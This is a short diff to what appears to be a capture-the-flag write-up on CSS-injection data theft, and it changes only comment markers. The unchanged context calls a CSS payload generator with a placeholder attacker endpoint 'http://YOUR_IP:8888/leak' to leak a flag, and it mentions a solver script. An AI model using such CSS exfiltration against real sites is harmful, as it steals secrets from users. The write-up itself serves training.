@@ -191,7 +191,7 @@ def generate_css(known_prefix, attacker_url):
 
     return "\n".join(css_rules)
 
-## Example usage:
+# Example usage:
 css_payload = generate_css("Pioneers25{", "http://YOUR_IP:8888/leak")
 ```
 
@@ -212,7 +212,7 @@ css_payload = generate_css("Pioneers25{", "http://YOUR_IP:8888/leak")
 The `solver.py` script automates the entire process:
 
 ```bash
-## Edit solver.py to set your attacker IP
+# Edit solver.py to set your attacker IP
 python solver.py
 ```
 
